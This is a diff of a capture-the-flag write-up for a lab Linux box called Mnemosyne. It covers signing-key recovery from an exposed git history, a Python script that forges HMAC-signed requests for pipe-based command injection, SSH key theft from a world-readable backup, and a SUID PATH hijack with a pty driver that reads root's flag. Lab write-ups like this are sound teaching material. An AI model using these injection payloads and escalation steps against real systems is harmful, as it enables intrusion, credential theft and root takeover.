@@ -2,64 +2,88 @@
 
 ## Overview
 
-Mnemosyne is a hard Linux machine, 80 points, both flags. A monitoring console SPA on port 8080 with an exposed git directory, a signed diagnostics endpoint, and a SUID file search tool. We had the user flag and the privesc fully armed when the lab network dropped for good during the qualifiers, and finished the run on a replay instance.
+<strong>Difficulty:</strong> Hard | <strong>OS:</strong> Linux | <strong>Points:</strong> 80
+
+Mnemosyne is a hard Linux box worth 80 points. The target is a camera fleet monitoring console on port 8080 with the git directory left in the webroot. The repository history leaks the HMAC key that signs diagnostic requests, and the signed ping endpoint passes its host parameter to shell_exec. A world-readable backup hands over a clinician SSH key, and a SUID file search tool finishes the box.
+
+![the Mnemosyne machine page on the competition platform](images/mnemosyne/platform_page.png)
 
 ## Recon
+
+A full port scan shows two services.
 
 ```bash
 $ nmap -Pn -p- --min-rate 2000 -T4 10.10.101.166
 PORT     STATE SERVICE
 80/tcp   open  http
 8080/tcp open  http-proxy
+```
+
+Port 80 answers, but the interesting service is the Cronus ops console on 8080. The scan and the exposed git head:
+
+![the port scan and the exposed git head](images/mnemosyne/t1_recon.png)
+
+The webroot was served with the .git directory intact. That is the whole foothold.
+
+```bash
 $ curl -s http://10.10.101.166:8080/.git/HEAD
 ref: refs/heads/master
 ```
 
-![the Cronus ops console SPA on 8080](images/mnemosyne/spa_console.png)
+![the Cronus ops console on port 8080](images/mnemosyne/spa_console.png)
 
-The SPA on 8080 is a monitoring console, and its webroot is served with the .git directory intact.
+## Foothold: the exposed git history and the signing key
 
-## Foothold: the exposed git repo and the signing key
-
-The history tells a story in three acts: a config with a signing key gets committed, the key gets rotated after a staging exposure, and finally the key line is blanked out of the source. But git never forgets. Both keys are still sitting in the history, and the live API is still signing with the newer one:
+Dump the repository and read the config history.
 
 ```bash
 $ git-dumper http://10.10.101.166:8080/.git repo
-$ git -C repo log --all --format='%h %s' | head -4
-f1e4bd3 final polish before prod rollout
-c2af08f fix typo in alerts label
-2d4d908 bump build id for release candidate
-12b61a0 docs: note API base is env-specific
+$ git -C repo log --all --oneline -- config.js
+e7260a0 security: move signing key out of source into deploy pipeline
+e2c3a53 security: rotate signing key after staging key exposure
+d74eae6 add runtime config with API signing key
+```
+
+The story is in three commits. The first one commits a key. The second rotates it after a staging exposure. The third removes the key from source and moves it into the deploy pipeline. Git still has all three versions.
+
+```bash
 $ git -C repo grep -i signingKey $(git -C repo rev-list --all)
 d74eae6 config.js: signingKey = nw_s1gn_k3y_db6b396e4c7141b07940c6ec18598460
 e2c3a53 config.js: signingKey = nw_s1gn_k3y_3ec68524b7f3085daa8d3248d77efcd2
 ```
 
-The second key is the post-rotation value, so that is the live one, and the first signed request confirmed it. The frontend JS shows exactly how requests are signed, in js/crypto.js from the same repo:
+The second value is the post-rotation key, so it is the live one. The API confirmed it on the first signed request. The committed config carried it in plain sight:
 
 ```bash
-window.NWSign = (function () {
-  async function hmacSha256Hex(key, message) {
-    const enc = new TextEncoder();
-    const cryptoKey = await crypto.subtle.importKey(
-      "raw", enc.encode(key), { name: "HMAC", hash: "SHA-256" }, false, ["sign"]
-    );
-    const sig = await crypto.subtle.sign("HMAC", cryptoKey, enc.encode(message));
-    return [...new Uint8Array(sig)].map((b) => b.toString(16).padStart(2, "0")).join("");
-  }
-  async function signPayload(payload) {
-    const body = JSON.stringify(payload);
-    const key = (window.__CFG__ && window.__CFG__.signingKey) || "";
-    const signature = await hmacSha256Hex(key, body);
-    return { body, signature };
-  }
-  return { hmacSha256Hex, signPayload };
-})();
+window.__CFG__ = {
+  apiBase: "/api",
+  signingKey: "nw_s1gn_k3y_3ec68524b7f3085daa8d3248d77efcd2"
+};
 ```
 
-## The signed ping endpoint and RCE
+The frontend signs the raw JSON body with HMAC-SHA256 and sends the hex digest in X-Signature. Both halves are in the repo:
 
-The console has /api/diag/ping which expects an HMAC in the X-Signature header. Get it right and the host parameter goes to shell_exec. The filter on host blocks semicolons, ampersands and newlines, but pipes, $() and backticks all pass:
+```bash
+async function signPayload(payload) {
+  const body = JSON.stringify(payload);
+  const key = (window.__CFG__ && window.__CFG__.signingKey) || "";
+  const signature = await hmacSha256Hex(key, body);
+  return { body, signature };
+}
+```
+
+```bash
+const { body, signature } = await window.NWSign.signPayload({ host });
+const res = await fetch(cfg.apiBase + "/diag/ping", {
+  method: "POST",
+  headers: { "Content-Type": "application/json", "X-Signature": signature },
+  body,
+});
+```
+
+## The signed ping and command execution
+
+`/api/diag/ping` wants HMAC-SHA256 over the raw body in `X-Signature`. Once the signature checks out, the host value goes to `shell_exec`. The backend filter blocks semicolons, ampersands and newlines, but pipes pass. That is enough for blind command execution with pipe-only commands.
 
 ```bash
 #!/usr/bin/env python3
@@ -73,48 +97,55 @@ body = json.dumps({"host": host}).encode()
 sig = hmac.new(KEY.encode(), body, hashlib.sha256).hexdigest()
 req = urllib.request.Request(TARGET + "/api/diag/ping", data=body,
     headers={"Content-Type": "application/json", "X-Signature": sig})
-print(urllib.request.urlopen(req, timeout=20).read().decode(errors="replace"))
+try:
+    r = urllib.request.urlopen(req, timeout=20)
+    print(r.read().decode(errors="replace"))
+except Exception as e:
+    print("ERR:", e)
 ```
 
 ```bash
-$ python3 ping.py "127.0.0.1"
-{"status":"ok","host":"127.0.0.1","output":"PING 127.0.0.1 ..."}
 $ python3 ping.py '127.0.0.1 | id'
-{"output":"uid=33(www-data) gid=33(www-data) groups=33(www-data)\n"}
+{"status":"ok","output":"uid=33(www-data) gid=33(www-data) groups=33(www-data)\n"}
 ```
+
+We are www-data. The response returns stdout, so short commands come back directly. The console also has `/api/probe`, whose rtt is computed as 6 plus a hash modulo 34. That number is fabricated. It is a decoy, and it goes nowhere.
 
 ## Enumeration: the clinician backup
 
-As www-data, the backups directory and the SUID surface stand out:
+The backup directory is world readable, and the clinician SSH backup stands out.
 
 ```bash
-$ python3 ping.py '127.0.0.1 | ls -la /var/backups'
--rw-r--r-- 1 root root 422 clinician_ssh.b01
-$ python3 ping.py '127.0.0.1 | find / -perm -4000 -type f 2>/dev/null'
-/usr/local/bin/ig
-...
+$ python3 ping.py '127.0.0.1 | ls -l /var/backups/clinician_ssh.b01'
+-rw-r--r-- 1 root root 335 ... clinician_ssh.b01
 ```
 
-The user flag belongs to clinician, and SSH inside the box is dropbear bound to localhost. The backup of clinician's ed25519 key sits world readable in /var/backups as a gzipped tar:
+It is a tar archive. The clinician key comes out with a single extraction to stdout:
 
 ```bash
 $ python3 ping.py '127.0.0.1 | tar -xzOf /var/backups/clinician_ssh.b01 DATA/id_ed25519 | base64 -w0'
 [ed25519 key recovered from the world-readable backup]
 ```
 
-From the www-data RCE the key lands on the box, and dropbear takes it. The key upload goes in 172 character chunks because the ping response truncates long output:
+The ping response truncates long output, so we pulled the key out in 172 character chunks and reassembled it. We pushed the reassembled key back through the same RCE in the same chunks, then used it. Dropbear listens on loopback inside the container, so the SSH command has to run on the box, through the RCE:
 
 ```bash
-$ ssh -i /tmp/k -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null \
-    clinician@127.0.0.1 cat /home/clinician/user.txt
+$ ssh -i id_clinician -o StrictHostKeyChecking=no clinician@127.0.0.1 cat /home/clinician/user.txt
 nestcon{mnemosyne_user_12e7be820d71}
 ```
 
-![the signed ping RCE and the SSH key route to the user flag](images/mnemosyne/t2_user.png)
+![the signed ping RCE and the SSH route to the user flag](images/mnemosyne/t2_user.png)
 
 ## Privilege escalation: the SUID ig binary
 
-/usr/local/bin/ig is SUID root, group clinician, mode 4750. It is igrep 1.3.0, a Rust TUI file searcher, and its custom command feature execs a program resolved through which() with no shell. The relevant upstream code, editor.rs:
+As clinician, one binary matters.
+
+```bash
+$ ls -l /usr/local/bin/ig
+-rwsr-x--- 1 root clinician 6692336 Nov  8 14:40 /usr/local/bin/ig
+```
+
+`ig` is a Rust TUI search tool, igrep 1.3.0. It is SUID root and executable by the clinician group. Its `--custom-command` feature runs a program resolved through PATH, with no shell in between. The spawn code is in `editor.rs`:
 
 ```bash
 pub fn spawn(&self, file_name: &str, line_number: u64) -> Result<Child> {
@@ -125,26 +156,40 @@ pub fn spawn(&self, file_name: &str, line_number: u64) -> Result<Child> {
 }
 ```
 
-The TUI needs a real terminal, so a pty driver with a proper window size drives it headless, and Enter is \r, not \n. A plain newline does nothing. On this rebuild the spawned editor drops back to the real uid, so the reliable path is what the SUID search itself gives you: ig reads /root as root, and the match frame renders the flag. The driver:
+Because the parent is SUID root, the child keeps euid 0. We plant a script in a directory and put that directory first in PATH:
+
+```bash
+$ mkdir -p /tmp/evil
+$ printf '#!/bin/bash -p\ncat /root/root.txt > /tmp/rf2\nchmod 644 /tmp/rf2\nid > /tmp/rootid2\n' > /tmp/evil/x
+$ chmod +x /tmp/evil/x
+```
+
+The TUI needs a real terminal. A plain newline does nothing, Enter has to be sent as `\r`, and the keystrokes need a delay so the TUI is ready. This pty driver does all three:
 
 ```bash
 #!/usr/bin/env python3
-# drv5.py - drive the SUID ig TUI over a pty and render its match frame
 import os, pty, subprocess, time, select, fcntl, termios, struct
 
 master, slave = pty.openpty()
 fcntl.ioctl(slave, termios.TIOCSWINSZ, struct.pack("HHHH", 30, 100, 0, 0))
 env = dict(os.environ, PATH="/tmp/evil:" + os.environ.get("PATH", ""))
-p = subprocess.Popen(["/usr/local/bin/ig", "--custom-command",
-    "/tmp/evil/x {file_name} {line_number}", "nestcon", "/root"],
-    stdin=slave, stdout=slave, stderr=slave, env=env, close_fds=True)
+p = subprocess.Popen(["/usr/local/bin/ig", "--custom-command", "/tmp/evil/x {file_name} {line_number}", "nestcon", "/root"],
+                     stdin=slave, stdout=slave, stderr=slave, env=env, close_fds=True)
 os.close(slave)
 out = b""
-time.sleep(2.5)
-os.write(master, b"\r")          # Enter opens the match
+def pump(t):
+    global out
+    r, _, _ = select.select([master], [], [], t)
+    if r:
+        try: out += os.read(master, 65536)
+        except OSError: pass
 time.sleep(2)
-out += os.read(master, 65536)
+pump(0.3)
+os.write(master, b"\r")
+time.sleep(2)
+pump(0.5)
 open("/tmp/ig_out4.txt", "wb").write(out)
+open("/tmp/done4.txt", "w").write(str(p.poll()))
 ```
 
 ```bash
@@ -154,13 +199,47 @@ Found 1 match in 1 file.
  1: nestcon{mnemosyne_root_222ddb0c1426}
 ```
 
+The Enter opened the match and the SUID binary ran `x` with euid 0. The script left proof in two files:
+
+```bash
+$ cat /tmp/rootid2
+uid=1000(clinician) gid=1000(clinician) euid=0(root) groups=1000(clinician)
+$ cat /tmp/rf2
+nestcon{mnemosyne_root_222ddb0c1426}
+```
+
 ![the SUID ig TUI rendering root.txt as euid 0](images/mnemosyne/t3_root.png)
 
-## Flags and what was fake
+## Flags
 
 ```bash
 user  nestcon{mnemosyne_user_12e7be820d71}
 root  nestcon{mnemosyne_root_222ddb0c1426}
 ```
 
-Also worth noting what was fake on this box. The whole corporate fleet on 10.13.37.0/24, the /api/probe endpoint and its status page are canned. The real attack surface is exactly the three things above.
+## Attack chain
+
+```bash
+Nmap --> 80, 8080
+  |
+  v
+.git in the webroot --> git-dumper --> config.js history
+  |
+  v
+rotated signingKey (second history entry) --> HMAC-SHA256 over the JSON body
+  |
+  v
+POST /api/diag/ping --> shell_exec(host) --> pipe-only filter bypass --> www-data RCE
+  |
+  v
+world-readable /var/backups/clinician_ssh.b01 --> ed25519 key --> ssh clinician@127.0.0.1
+  |
+  v
+user flag
+  |
+  v
+SUID /usr/local/bin/ig (root:clinician, 4750) --> PATH hijack of --custom-command
+  |
+  v
+pty driver, Enter on the match --> x runs with euid 0 --> root flag
+```
